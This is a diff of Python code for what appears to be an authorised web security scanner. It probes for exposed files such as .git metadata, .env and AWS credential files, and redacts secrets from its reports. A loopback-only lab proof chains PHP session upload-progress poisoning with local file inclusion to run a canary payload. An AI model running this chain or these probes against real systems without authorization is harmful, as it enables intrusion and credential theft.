+    if banners:
+        return Check(
+            id="server_disclosure",
+            title="Technology banner disclosure",
+            status="warn",
+            severity="low",
+            summary="Response headers disclose technology details: " + ", ".join(banners) + ".",
+            evidence={"banners": banners},
+            recommendation="Remove version banners at the server or reverse proxy.",
+        )
+    return Check(
+        id="server_disclosure",
+        title="Technology banner disclosure",
+        status="pass",
+        severity="info",
+        summary="No obvious server or framework version banners were returned.",
+        evidence={"banners": {}},
+        recommendation="Keep banner suppression enabled after upgrades.",
+    )
+
+
+def _looks_like_directory_index(body: str) -> bool:
+    return bool(
+        re.search(r"<title>\s*index of", body, re.IGNORECASE)
+        or re.search(r"directory listing for", body, re.IGNORECASE)
+        or re.search(r"\[to parent directory\]", body, re.IGNORECASE)
+    )
+
+
+def check_directory_listing(target: Target, meta: dict[str, Any]) -> Check:
+    body = (meta.get("body_head") or meta.get("body_snippet") or "")
+    exposed: list[dict[str, str]] = []
+    if _looks_like_directory_index(body):
+        exposed.append({"url": meta.get("url", ""), "body_snippet": body[:500]})
+    common_paths = ["/uploads/", "/files/", "/backups/", "/assets/"]
+    for path in common_paths:
+        url = target.base_url + path
+        response = request_once("GET", url, timeout=5.0, verify_tls=target.verify_tls)
+        if not response["ok"] or response["status"] >= 400:
+            continue
+        if _looks_like_directory_index(response["body"]):
+            exposed.append(
+                {
+                    "url": url,
+                    "status": response["status"],
+                    "body_snippet": response["body"][:500],
+                }
+            )
+    if exposed:
+        return Check(
+            id="directory_listing",
+            title="Directory indexing",
+            status="warn",
+            severity="medium",
+            summary=f"Directory indexes were detected at {len(exposed)} path(s).",
+            evidence={"exposed": exposed, "tested_paths": ["/", *common_paths]},
+            recommendation="Disable automatic directory indexes at the web server.",
+        )
+    return Check(
+        id="directory_listing",
+        title="Directory indexing",
+        status="pass",
+        severity="info",
+        summary="No directory index was detected at the root or common upload paths.",
+        evidence={"tested_paths": ["/", *common_paths]},
+        recommendation="Keep autoindex disabled and review static file exposure.",
+    )
+
+
+def check_exposed_files(target: Target) -> Check:
+    started = time.monotonic()
+    probes = [
+        {
+            "path": "/.git/HEAD",
+            "test": lambda body: body.startswith("ref:") or "refs/heads/" in body[:300],
+            "severity": "critical",
+            "status": "fail",
+            "label": "Git metadata is readable",
+            "recommendation": "Block access to .git and rebuild from a clean deployment artifact.",
+        },
+        {
+            "path": "/.git/config",
+            "test": lambda body: "[core]" in body and (
+                "repositoryformatversion" in body.lower() or "bare =" in body.lower()
+            ),
+            "severity": "critical",
+            "status": "fail",
+            "label": "Git configuration is readable",
+            "recommendation": "Block access to .git and rotate any credentials in the repository config.",
+        },
+        {
+            "path": "/.env",
+            "test": lambda body: bool(re.search(r"(?m)^[A-Z][A-Z0-9_]{2,}=", body))
+            and "<html" not in body.lower(),
+            "severity": "high",
+            "status": "fail",
+            "label": "Environment file is readable",
+            "recommendation": "Block dotfiles at the edge and rotate any exposed secrets.",
+        },
+        {
+            "path": "/.aws/credentials",
+            "test": lambda body: "aws_access_key_id" in body.lower()
+            or "aws_secret_access_key" in body.lower(),
+            "severity": "critical",
+            "status": "fail",
+            "label": "Cloud credential file is readable",
+            "recommendation": "Block dotfiles and rotate the exposed cloud credentials.",
+        },
+        {
+            "path": "/.DS_Store",
+            "test": lambda body: "Bud1" in body,
+            "severity": "low",
+            "status": "warn",
+            "label": "Finder metadata is readable",
+            "recommendation": "Block .DS_Store files and remove them from deployment artifacts.",
+        },
+        {
+            "path": "/backup.zip",
+            "test": lambda body: body.startswith("PK\x03\x04"),
+            "severity": "high",
+            "status": "fail",
+            "label": "Backup archive is downloadable",
+            "recommendation": "Remove backups from the web root and store them in controlled storage.",
+        },
+        {
+            "path": "/wp-config.php.bak",
+            "test": lambda body: "db_password" in body.lower() or "db_name" in body.lower(),
+            "severity": "critical",
+            "status": "fail",
+            "label": "Application configuration backup is readable",
+            "recommendation": "Remove configuration backups and rotate exposed database credentials.",
+        },
+        {
+            "path": "/WEB-INF/web.xml",
+            "test": lambda body: "<web-app" in body.lower() or "<servlet" in body.lower(),
+            "severity": "high",
+            "status": "fail",
+            "label": "Java web application descriptor is readable",
+            "recommendation": "Block WEB-INF at the edge and review application routing.",
+        },
+        {
+            "path": "/actuator/env",
+            "test": lambda body: '"propertysources"' in body.lower()
+            or ('"spring' in body.lower() and '"profiles"' in body.lower()),
+            "severity": "high",
+            "status": "fail",
+            "label": "Spring Boot actuator environment is readable",
+            "recommendation": "Restrict actuator endpoints and remove secret values from exposed environment data.",
+        },
+        {
+            "path": "/server-status",
+            "test": lambda body: "apache server status" in body.lower(),
+            "severity": "medium",
+            "status": "warn",
+            "label": "Server status page is exposed",
+            "recommendation": "Restrict server-status to trusted management networks.",
+        },
+        {
+            "path": "/phpinfo.php",
+            "test": lambda body: "phpinfo()" in body.lower()
+            or ("php version" in body.lower() and "php credits" in body.lower()),
+            "severity": "medium",
+            "status": "warn",
+            "label": "phpinfo() page is exposed",
+            "recommendation": "Remove diagnostic endpoints from production.",
+        },
+    ]
+    attempts: list[dict[str, Any]] = []
+    findings: list[dict[str, Any]] = []
+    security_txt = False
+    for probe in probes:
+        url = target.base_url + probe["path"]
+        response = request_once("GET", url, timeout=6.0, verify_tls=target.verify_tls)
+        body = response["body"] or ""
+        hit = bool(response["ok"] and response["status"] == 200 and probe["test"](body))
+        attempts.append(
+            {
+                "path": probe["path"],
+                "status": response["status"],
+                "detected": hit,
+                "error": response["error"],
+            }
+        )
+        if hit:
+            findings.append(
+                {
+                    "path": probe["path"],
+                    "label": probe["label"],
+                    "severity": probe["severity"],
+                    "status": probe["status"],
+                }
+            )
+    security_url = target.base_url + "/.well-known/security.txt"
+    security_response = request_once("GET", security_url, timeout=6.0, verify_tls=target.verify_tls)
+    if (
+        security_response["ok"]
+        and security_response["status"] == 200
+        and "contact:" in (security_response["body"] or "").lower()
+    ):
+        security_txt = True
+    attempts.append(
+        {
+            "path": "/.well-known/security.txt",
+            "status": security_response["status"],
+            "detected": security_txt,
+            "error": security_response["error"],
+        }
+    )
+    duration = int((time.monotonic() - started) * 1000)
+    evidence = {
+        "attempts": attempts,
+        "findings": findings,
+        "security_txt_published": security_txt,
+        "scope": "short high-signal path list",
+    }
+    if findings:
+        top = max(findings, key=lambda item: SEVERITY_ORDER.get(item["severity"], 0))
+        return Check(
+            id="exposed_files",
+            title="Sensitive file exposure",
+            status=top["status"],
+            severity=top["severity"],
+            summary="; ".join(item["label"] for item in findings) + ".",
+            evidence=evidence,
+            recommendation=top["recommendation"],
+            duration_ms=duration,
+        )
+    summary = "No sensitive files were detected in the tested path set."
+    if security_txt:
+        summary += " A security.txt policy is published."
+    return Check(
+        id="exposed_files",
+        title="Sensitive file exposure",
+        status="pass",
+        severity="info",
+        summary=summary,
+        evidence=evidence,
+        recommendation="Keep deployment artifacts clean and block dotfiles at the edge.",
+        duration_ms=duration,
+    )
+
+
+def lab_proof(target: Target, session_paths: list[str]) -> Check:
+    if not target.is_loopback:
+        return Check(
+            id="lab_chain_a",
+            title="Controlled lab proof (session injection + LFI)",
+            status="info",
+            severity="info",
+            summary="Skipped: the controlled proof only runs against loopback lab targets.",
+            evidence={"reason": "non-loopback target"},
+            recommendation="Use the bundled lab or an isolated loopback environment.",
+        )
+    started = time.monotonic()
+    canary = "VV_CANARY_" + secrets.token_hex(8)
+    sid = "vvlab" + secrets.token_hex(10)
+    php_code = f'<?php echo "{canary}"; ?>'
+    escaped = php_code.replace('"', '\\"')
+    boundary = "vvlab" + secrets.token_hex(8)
+    body = multipart_body(
+        fields=[("PHP_SESSION_UPLOAD_PROGRESS", "x"), ("PHPSESSID", sid)],
+        files=[("f", escaped, b"Z", "application/octet-stream")],
+        boundary=boundary,
+    )
+    plant_url = target.base_url + "/index.php"
+    plant = request_once(
+        "POST",
+        plant_url,
+        headers={
+            "Content-Type": f"multipart/form-data; boundary={boundary}",
+            "Cookie": f"PHPSESSID={sid}",
+        },
+        data=body,
+        timeout=10.0,
+        verify_tls=target.verify_tls,
+    )
+    attempts: list[dict[str, Any]] = []
+    found_path = None
+    for session_path in session_paths:
+        session_file = f"{session_path.rstrip('/')}/sess_{sid}"
+        lfi_url = target.base_url + "/vuln.php?page=" + quote(session_file, safe="")
+        lfi = request_once(
+            "GET",
+            lfi_url,
+            headers={"Cookie": f"PHPSESSID={sid}"},
+            timeout=8.0,
+            verify_tls=target.verify_tls,
+        )
+        hit = canary in (lfi["body"] or "")
+        attempts.append(
+            {
+                "session_file": session_file,
+                "status": lfi["status"],
+                "canary_found": hit,
+                "error": lfi["error"],
+                "body_snippet": (lfi["body"] or "")[:300],
+            }
+        )
+        if hit:
+            found_path = session_file
+            break
+    duration = int((time.monotonic() - started) * 1000)
+    evidence = {
+        "plant_url": plant_url,
+        "plant_status": plant["status"],
+        "session_paths_tried": session_paths,
+        "attempts": attempts,
+        "canary": canary,
+        "note": (
+            "This proves raw filename storage in the session file plus an LFI sink. "
+            "It is not a proof of the configured PHP advisory set."
+        ),
+    }
+    if found_path:
+        return Check(
+            id="lab_chain_a",
+            title="Controlled lab proof (session injection + LFI)",
+            status="confirmed",
+            severity="critical",
+            summary=(
+                "The lab canary executed through a poisoned session file and the lab LFI sink. "
+                "This confirms the session-filename injection primitive in this environment."
+            ),
+            evidence={**evidence, "confirmed_session_file": found_path},
+            recommendation=(
+                "Remove LFI sinks and do not rely on the PHP patch to fix this chain. "
+                "This is a demonstration primitive, not a core-CVE confirmation."
+            ),
+            duration_ms=duration,
+        )
+    return Check(
+        id="lab_chain_a",
+        title="Controlled lab proof (session injection + LFI)",
+        status="fail",
+        severity="info",
+        summary="The lab canary was not observed. Check that the lab is running with cleanup disabled.",
+        evidence=evidence,
+        recommendation="Start the bundled lab and confirm session.save_path and session.upload_progress.cleanup=Off.",
+        duration_ms=duration,
+    )
+
+
+def summarize(
+    checks: list[Check],
+    target: Target,
+    meta: dict[str, Any],
+    modules: list[str],
+) -> dict[str, Any]:
+    findings = [check for check in checks if check.status in ("fail", "warn", "confirmed")]
+    findings.sort(
+        key=lambda check: (
+            SEVERITY_ORDER.get(check.severity, 0),
+            STATUS_ORDER.get(check.status, 0),
+        ),
+        reverse=True,
+    )
+    risk = findings[0].severity if findings else "info"
+    severity_counts = {level: 0 for level in ("critical", "high", "medium", "low", "info")}
+    status_counts = {value: 0 for value in ("pass", "warn", "fail", "confirmed", "unknown", "info")}
+    for check in checks:
+        severity_counts[check.severity] = severity_counts.get(check.severity, 0) + 1
+        status_counts[check.status] = status_counts.get(check.status, 0) + 1
+    affected = status_counts.get("fail", 0) + status_counts.get("confirmed", 0)
+    indicators = status_counts.get("warn", 0)
+    headline = {
+        "critical": "Critical exposure found — remediate immediately",
+        "high": "High-risk findings need attention",
+        "medium": "Medium-risk hardening issues found",
+        "low": "Low-risk hardening opportunities found",
+        "info": "No confirmed vulnerabilities from available signals",
+    }.get(risk, "Review the findings")
+    summary: dict[str, Any] = {
+        "risk": risk,
+        "headline": headline,
+        "counts": {
+            "total": len(checks),
+            "findings": len(findings),
+            "affected": affected,
+            "indicators": indicators,
+            "passed": status_counts.get("pass", 0),
+            "informational": status_counts.get("info", 0) + status_counts.get("unknown", 0),
+        },
+        "severity_counts": severity_counts,
+        "status_counts": status_counts,
+        "findings": [check.as_dict() for check in findings],
+        "modules": modules,
+        "target": {
+            "url": target.original,
+            "resolved_ips": target.ips,
+            "loopback": target.is_loopback,
+            "php_version": meta.get("php_version"),
+            "sapi": meta.get("sapi"),
+        },
+    }
+
+    version_check = next((check for check in checks if check.id == "version"), None)
+    if version_check is not None:
+        upload_check = next((check for check in checks if check.id == "upload_progress"), None)
+        session_check = next((check for check in checks if check.id == "session_id_injection"), None)
+        session_exposure = next((check for check in checks if check.id == "session_exposure"), None)
+        upload_indicator = (upload_check is not None and upload_check.status == "warn") or (
+            session_check is not None and session_check.status == "warn"
+        )
+        session_indicator = session_exposure is not None and session_exposure.status == "warn"
+        version_affected = version_check.status == "fail"
+        cve_results: dict[str, dict[str, str]] = {}
+        for cve_id in vulnerability_cve_ids("php2shell"):
+            if version_affected and (upload_indicator or session_indicator):
+                cve_status = "likely"
+                detail = version_check.summary + " A session-related exposure indicator was also observed."
+            elif version_affected:
+                cve_status = "affected"
+                detail = version_check.summary
+            elif version_check.status == "pass":
+                cve_status = "fixed"
+                detail = version_check.summary
+            else:
+                cve_status = "unknown"
+                detail = version_check.summary
+            cve_results[cve_id] = {"status": cve_status, "detail": detail}
+        summary["cves"] = cve_results
+    chain_a = next((check for check in checks if check.id == "lab_chain_a"), None)
+    if chain_a is not None:
+        lab_status = "skipped"
+        if chain_a.status == "confirmed":
+            lab_status = "confirmed"
+        elif chain_a.status == "fail":
+            lab_status = "not_confirmed"
+        summary["lab_chain_a"] = {"status": lab_status, "detail": chain_a.summary}
+    return summary
+
+
+SENSITIVE_PAIR_RE = re.compile(
+    r"(?i)\b("
+    r"phpsessid|jsessionid|asp\.net_sessionid|sessionid|session_id|"
+    r"token|access_token|refresh_token|password|passwd|secret|"
+    r"api[_-]?key|csrf|xsrf"
+    r")\b(\s*[=:]\s*)([^\s;&\"'<>]+)"
+)
+BEARER_TOKEN_RE = re.compile(r"(?i)\b(Bearer\s+)[A-Za-z0-9._~+/=-]+")
+SENSITIVE_TEXT_KEYS = {
+    "body",
+    "body_head",
+    "body_snippet",
+    "response_body",
+    "request_body",
+}
+SENSITIVE_COOKIE_KEYS = {"set_cookie", "php_cookies"}
+SENSITIVE_HEADER_NAMES = {"cookie", "set-cookie", "authorization", "proxy-authorization"}
+
+
+def redact_sensitive_text(value: str) -> str:
+    text = BEARER_TOKEN_RE.sub(r"\1[redacted]", str(value))
+    return SENSITIVE_PAIR_RE.sub(r"\1\2[redacted]", text)
+
+
+def redact_cookie_value(value: str) -> str:
+    parts = str(value).split(";")
+    first = parts[0]
+    name, separator, _ = first.partition("=")
+    if separator:
+        parts[0] = f"{name.strip()}=[redacted]"
+    else:
+        parts[0] = "[redacted]"
+    return ";".join(parts)
+
+
+def _sanitize_headers(headers: dict[str, Any]) -> dict[str, Any]:
+    sanitized: dict[str, Any] = {}
+    for key, value in headers.items():
+        lowered = str(key).lower()
+        if lowered == "set-cookie" and isinstance(value, str):
+            sanitized[key] = redact_cookie_value(value)
+        elif lowered in SENSITIVE_HEADER_NAMES:
+            sanitized[key] = "[redacted]"
+        elif isinstance(value, (dict, list)):
+            sanitized[key] = _sanitize_node(value, lowered)
+        else:
+            sanitized[key] = value
+    return sanitized
+
+
+def _sanitize_node(value: Any, key: str = "") -> Any:
+    lowered = key.lower()
+    if isinstance(value, dict):
+        sanitized: dict[str, Any] = {}
+        for child_key, child_value in value.items():
+            child_lowered = str(child_key).lower()
+            if child_lowered == "headers" and isinstance(child_value, dict):
+                sanitized[child_key] = _sanitize_headers(child_value)
+            else:
+                sanitized[child_key] = _sanitize_node(child_value, child_lowered)
+        return sanitized
+    if isinstance(value, list):
+        return [_sanitize_node(item, lowered) for item in value]
+    if isinstance(value, str):
+        if lowered in SENSITIVE_TEXT_KEYS:
+            return redact_sensitive_text(value)
+        if lowered in SENSITIVE_COOKIE_KEYS:
+            return redact_cookie_value(value)
+        if lowered in SENSITIVE_HEADER_NAMES:
+            return "[redacted]"
+    return value
+
+
+def sanitize_report(report: dict[str, Any]) -> dict[str, Any]:
+    """Remove live credentials and session identifiers before storage or display."""
+    return _sanitize_node(copy.deepcopy(report))
+
+
+def run_verification(
+    target_url: str,
+    *,
+    path: str = "/",
+    probe_path: str | None = None,
+    authorized: bool = False,
+    authorization_reference: str = "",
+    enable_lab_proof: bool = False,
+    lab_session_paths: list[str] | None = None,
+    scope: str = "configured",
+    profile: str = "full",
+    modules: list[str] | None = None,
+) -> dict[str, Any]:
+    if not authorized:
+        raise ValueError("authorization attestation is required")
+    path = validate_path(path)
+    probe_path = validate_path(probe_path or path)
+    profile_key = (profile or "full").strip().lower()
+    if profile_key not in PROFILES:
+        raise ValueError("unknown profile")
+    known_modules = {module["id"] for module in MODULE_CATALOG}
+    raw_modules = modules if modules is not None else modules_for_profile(profile_key)
+    requested = list(
+        dict.fromkeys(str(module).strip().lower() for module in raw_modules if str(module).strip())
+    )
+    if modules is not None and not requested:
+        raise ValueError("at least one module is required")
+    unknown = sorted(set(requested) - known_modules)
+    if unknown:
+        raise ValueError(f"unknown module(s): {', '.join(unknown)}")
+    if enable_lab_proof and "php2shell" not in requested:
+        requested.append("php2shell")
+    target = parse_target(target_url, scope)
+    reference = (authorization_reference or "").strip()
+    if not target.is_loopback and len(reference) < 3:
+        raise ValueError(
+            "authorization_reference is required for non-loopback targets"
+        )
+    with pinned_dns(target), scan_budget():
+        return _run_scan(
+            target,
+            path=path,
+            probe_path=probe_path,
+            profile=profile_key,
+            requested=requested,
+            enable_lab_proof=enable_lab_proof,
+            lab_session_paths=lab_session_paths,
+        )
+
+
+def _run_scan(
+    target: Target,
+    *,
+    path: str,
+    probe_path: str,
+    profile: str,
+    requested: list[str],
+    enable_lab_proof: bool,
+    lab_session_paths: list[str] | None,
+) -> dict[str, Any]:
+    run_id = secrets.token_hex(10)
+    started = utc_now()
+    checks: list[Check] = []
+
+    checks.append(
+        Check(
+            id="scope",
+            title="Scope and authorization",
+            status="pass",
+            severity="info",
+            summary="Target resolved inside the configured scope.",
+            evidence={
+                "target": target.original,
+                "resolved_ips": target.ips,
+                "scope": target.scope,
+                "allowed_cidrs": [str(network) for network in allowed_networks(target.scope)],
+                "loopback": target.is_loopback,
+            },
+            recommendation="Keep the allowlist narrow and record authorization for every target.",
+        )
+    )
+
+    reachability, meta = check_reachability(target, path)
+    checks.append(reachability)
+    if reachability.status == "pass":
+        restricted = _restricted_reason(
+            meta.get("status"), meta.get("headers"), meta.get("body_head") or ""
+        )
+        if restricted:
+            checks.append(
+                Check(
+                    id="access_control",
+                    title="Access control or challenge response",
+                    status="unknown",
+                    severity="info",
+                    summary=(
+                        f"The target returned an access-control or challenge response ({restricted}). "
+                        "Content-based checks were skipped to avoid false findings."
+                    ),
+                    evidence={
+                        "url": meta.get("url", ""),
+                        "status": meta.get("status"),
+                        "reason": restricted,
+                    },
+                    recommendation=(
+                        "Confirm the target is reachable without a WAF challenge, "
+                        "authentication gate, or rate limit, then rerun the scan."
+                    ),
+                )
+            )
+        if "tls" in requested:
+            checks.append(check_tls(target, meta))
+            checks.append(check_hsts(target, meta))
+            checks.append(check_tls_certificate(target))
+            checks.append(check_tls_protocols(target))
+        if not restricted and "headers" in requested:
+            checks.append(check_security_headers(target, meta))
+        if not restricted and "cookies" in requested:
+            checks.append(check_cookies(target, meta))
+        if not restricted and "cors" in requested:
+            checks.append(check_cors(target, path))
+        if not restricted and "methods" in requested:
+            checks.append(check_http_methods(target, path))
+        if not restricted and "disclosure" in requested:
+            checks.append(check_server_disclosure(target, meta))
+        if not restricted and "listing" in requested:
+            checks.append(check_directory_listing(target, meta))
+        if not restricted and "exposure" in requested:
+            checks.append(check_exposed_files(target))
+        if not restricted and "php2shell" in requested:
+            checks.append(check_version(target, meta))
+            checks.append(check_deployment(target, meta))
+            checks.append(check_session_exposure(target, meta))
+            if enable_lab_proof and target.is_loopback:
+                upload_check, _ = check_upload_progress(target, probe_path)
+                checks.append(upload_check)
+                checks.append(check_session_id_injection(target, probe_path))
+                session_paths = lab_session_paths or ["/tmp/vv-sessions", "/tmp/sessions", "/tmp"]
+                checks.append(lab_proof(target, session_paths))
+            else:
+                checks.append(
+                    Check(
+                        id="active_probes",
+                        title="Active PHP session probes",
+                        status="info",
+                        severity="info",
+                        summary=(
+                            "Active session and upload probes were not run against this "
+                            "target; customer scans remain observational."
+                        ),
+                        evidence={"enabled": False, "lab_only": True},
+                        recommendation="Run active probes only in the bundled loopback lab.",
+                    )
+                )
+                checks.append(
+                    Check(
+                        id="lab_chain_a",
+                        title="Controlled lab proof (session injection + LFI)",
+                        status="info",
+                        severity="info",
+                        summary="Skipped: the controlled lab proof was not enabled.",
+                        evidence={"reason": "opt-in loopback lab only"},
+                        recommendation="Enable it only for the bundled loopback lab.",
+                    )
+                )
+    else:
+        checks.append(
+            Check(
+                id="scan_modules",
+                title="Selected scan modules",
+                status="unknown",
+                severity="info",
+                summary="Selected modules were skipped because the target was unreachable.",
+                evidence={"modules": requested},
+                recommendation="Fix connectivity and rerun the scan.",
+            )
+        )
+        if "php2shell" in requested:
+            checks.append(
+                Check(
+                    id="version",
+                    title=" / ".join(vulnerability_cve_ids("php2shell")) + " version exposure",
+                    status="unknown",
+                    severity="info",
+                    summary="Skipped because the target was unreachable.",
+                    evidence={},
+                    recommendation="Fix connectivity first.",
+                )
+            )
+
+    for check in checks:
+        check.module = CHECK_MODULES.get(check.id, check.module or "core")
+    summary = summarize(checks, target, meta, requested)
+    return sanitize_report(
+        {
+            "id": run_id,
+            "schema_version": REPORT_SCHEMA_VERSION,
+            "created_at": started,
+            "finished_at": utc_now(),
+            "target": target.original,
+            "path": path,
+            "probe_path": probe_path,
+            "profile": profile,
+            "modules": requested,
+            "authorized": True,
+            "summary": summary,
+            "checks": [check.as_dict() for check in checks],
+            "meta": meta,
+        }
+    )
